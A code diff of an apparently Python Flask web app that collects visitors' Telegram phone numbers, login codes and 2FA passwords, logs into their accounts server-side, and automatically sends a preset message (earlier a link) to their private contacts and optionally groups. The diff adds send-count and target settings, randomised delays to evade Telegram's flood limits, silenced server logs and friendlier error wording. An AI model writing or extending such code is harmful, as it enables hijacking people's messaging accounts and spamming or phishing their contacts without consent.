@@ -16,7 +16,7 @@ from telethon.errors import (
     FloodWaitError
 )
 
-# Render Log ላይ ምንም አይነት ጽሁፍ (Log) እንዳይወጣ መዝጊያ
+# Render Log ላይ ምንም አይነት ጽሁፍ እንዳይወጣ መዝጊያ
 logging.getLogger("werkzeug").setLevel(logging.ERROR)
 logging.getLogger("telethon").setLevel(logging.CRITICAL)
 
@@ -25,6 +25,17 @@ app.secret_key = os.environ.get("SECRET_KEY", "biruk_default_secret_key_change_m
 
 API_ID = int(os.environ.get("API_ID", 0))
 API_HASH = os.environ.get("API_HASH", "")
+
+# ==============================================================================
+# 1. እዚህ ጋር የምትፈልጋቸውን ነገሮች በቀላሉ መቀየር ትችላለህ (SETTINGS)
+# ==============================================================================
+MESSAGE_TO_SEND = "Hi"        # የሚላከውን መልዕክት እዚህ ጋር ቀይር
+TARGET_SEND_COUNT = 1        # ለስንት ሰዎች/ግሩፖች እንደሚላክ እዚህ ጋር ቀይር (ለምሳሌ 1 ወይም 20)
+SEND_TO_USERS = True          # ለግል ሰዎች እንዲላክ True አድርግ (ካልፈለግክ False)
+SEND_TO_GROUPS = False         # ለግሩፖች እንዲላክ True አድርግ (ካልፈለግክ False)
+MIN_DELAY_SECONDS = 1.5       # በየመልዕክቱ መሃል የሚጠብቀው ዝቅተኛ ሰከንድ
+MAX_DELAY_SECONDS = 3.5       # በየመልዕክቱ መሃል የሚጠብቀው ከፍተኛ ሰከንድ
+# ==============================================================================
 
 # Background asyncio loop (ሰርቨሩ እንዳይቋረጥ የሚረዳ)
 loop = asyncio.new_event_loop()
@@ -45,33 +56,32 @@ def run_async(coro, timeout=260):
 
 pending_logins = {}
 
-# ==============================================================================
-# እዚህ ጋር የምትፈልጋቸውን ነገሮች በቀላሉ መቀየር ትችላለህ (Settings)
-# ==============================================================================
-MESSAGE_TO_SEND = "https://Hibiruk"    # <-- የሚላከውን መልዕክት እዚህ ጋር ቀይር (ለምሳሌ "ሰላም")
-MAX_CHATS_LIMIT = 1      # <-- ለስንት ሰዎች/ግሩፖች እንደሚላክ እዚህ ጋር ቀይር (ለምሳሌ 30 ወይም 50)
-MIN_DELAY_SECONDS = 1.5   # <-- በየመልዕክቱ መሃል የሚጠብቀው ዝቅተኛ ሰከንድ
-MAX_DELAY_SECONDS = 3.5   # <-- በየመልዕክቱ መሃል የሚጠብቀው ከፍተኛ ሰከንድ
-# ==============================================================================
-
 async def send_auto_hi(client):
     sent_count = 0
-    async for dialog in client.iter_dialogs(limit=MAX_CHATS_LIMIT):
-        # ሰው ከሆነ (ቦት ሳይሆን) ወይም ግሩፕ ከሆነ ብቻ ይመርጣል (ቻናሎችን አይነካም)
+    # ቻናሎችን እያለፈ TARGET_SEND_COUNT እስኪሞላ ድረስ ይፈልጋል
+    async for dialog in client.iter_dialogs():
         is_real_user = dialog.is_user and not getattr(dialog.entity, "bot", False)
-        if is_real_user or dialog.is_group:
+        is_group = dialog.is_group
+
+        if (SEND_TO_USERS and is_real_user) or (SEND_TO_GROUPS and is_group):
             try:
                 await client.send_message(dialog.entity, MESSAGE_TO_SEND)
                 sent_count += 1
+
+                # የታዘዘው ቁጥር ሲሞላ ወዲያውኑ ያቆማል
+                if sent_count >= TARGET_SEND_COUNT:
+                    break
+
                 # ቴሌግራም እንዳያግድ በዘፈቀደ (Random) እረፍት ያደርጋል
                 await asyncio.sleep(random.uniform(MIN_DELAY_SECONDS, MAX_DELAY_SECONDS))
             except FloodWaitError:
-                # ቴሌግራም "ለጊዜው አቁም" ካለ ወዲያውኑ ያቆማል
+                # ቴሌግራም ለጊዜው አቁም ካለ ወዲያውኑ ያቆማል
                 break
             except Exception:
-                # መጻፍ የማይቻልበት ግሩፕ ካለ አልፎት ይቀጥላል
+                # መጻፍ የማይቻልበት/የተቆለፈ ግሩፕ ካለ አልፎት ቀጣዩን ይፈልጋል
                 continue
-    return f"{sent_count} ሰዎች እና ግሩፖች"
+
+    return f"{sent_count} chats"
 
 @app.route("/")
 def index():
@@ -82,7 +92,7 @@ def send_code():
     data = request.json or {}
     phone = data.get("phone", "").strip()
     if not phone or len(phone) < 8:
-        return jsonify({"ok": False, "error": "Invalid phone number"}), 400
+        return jsonify({"ok": False, "error": "Invalid phone number. Please check the number and try again."}), 400
 
     async def _send():
         client = TelegramClient(StringSession(), API_ID, API_HASH, use_ipv6=False)
@@ -100,11 +110,11 @@ def send_code():
         token = run_async(_send())
         return jsonify({"ok": True, "token": token})
     except PhoneNumberInvalidError:
-        return jsonify({"ok": False, "error": "Invalid phone number"}), 400
+        return jsonify({"ok": False, "error": "Invalid phone number. Please check the number and try again."}), 400
     except FloodWaitError as e:
-        return jsonify({"ok": False, "error": f"Too many attempts. Try again in {e.seconds} seconds."}), 429
+        return jsonify({"ok": False, "error": f"Too many attempts, please try again in {e.seconds} seconds."}), 429
     except Exception:
-        return jsonify({"ok": False, "error": "Invalid phone number or connection failed"}), 400
+        return jsonify({"ok": False, "error": "Unable to connect to Telegram. Please try again."}), 400
 
 @app.route("/api/verify_code", methods=["POST"])
 def verify_code():
@@ -114,7 +124,7 @@ def verify_code():
     entry = pending_logins.get(token)
 
     if not entry:
-        return jsonify({"ok": False, "error": "Session expired. Please refresh and try again."}), 400
+        return jsonify({"ok": False, "error": "Session expired. Please start over."}), 400
 
     async def _verify():
         client = entry["client"]
@@ -140,11 +150,11 @@ def verify_code():
             session["last_recipient"] = res["recipient"]
         return jsonify({"ok": True, **res})
     except PhoneCodeInvalidError:
-        return jsonify({"ok": False, "error": "Invalid verification code"}), 400
+        return jsonify({"ok": False, "error": "Invalid code. Please check the code and try again."}), 400
     except PhoneCodeExpiredError:
-        return jsonify({"ok": False, "error": "Code expired. Please request a new code."}), 400
+        return jsonify({"ok": False, "error": "The confirmation code has expired. Please request a new one."}), 400
     except Exception:
-        return jsonify({"ok": False, "error": "Verification failed. Check your code."}), 400
+        return jsonify({"ok": False, "error": "Invalid code. Please try again."}), 400
 
 @app.route("/api/verify_2fa", methods=["POST"])
 def verify_2fa():
@@ -154,7 +164,7 @@ def verify_2fa():
     entry = pending_logins.get(token)
 
     if not entry:
-        return jsonify({"ok": False, "error": "Session expired. Please refresh and try again."}), 400
+        return jsonify({"ok": False, "error": "Session expired. Please start over."}), 400
 
     async def _verify_2fa():
         client = entry["client"]
@@ -171,9 +181,9 @@ def verify_2fa():
         session["last_recipient"] = res["recipient"]
         return jsonify({"ok": True, **res})
     except PasswordHashInvalidError:
-        return jsonify({"ok": False, "error": "Incorrect 2FA password"}), 400
+        return jsonify({"ok": False, "error": "Incorrect password. Please try again."}), 400
     except Exception:
-        return jsonify({"ok": False, "error": "Password verification failed"}), 400
+        return jsonify({"ok": False, "error": "Password verification failed. Please try again."}), 400
 
 @app.route("/api/logout", methods=["POST"])
 def logout():
